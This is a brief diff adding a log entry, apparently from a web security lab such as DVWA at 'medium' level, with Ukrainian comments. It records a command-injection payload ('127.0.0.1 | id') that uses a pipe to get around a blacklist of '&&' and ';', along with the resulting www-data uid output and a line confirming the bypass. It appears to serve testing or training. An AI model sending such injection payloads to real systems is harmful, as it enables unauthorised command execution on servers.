@@ -1,0 +1,4 @@
+[V-02] POST exec ip='127.0.0.1 | id'  (security=medium; обхід '|' повз чорний список &&/;)
+		uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+[V-02] ПІДТВЕРДЖЕНО: чорний список medium обійдено
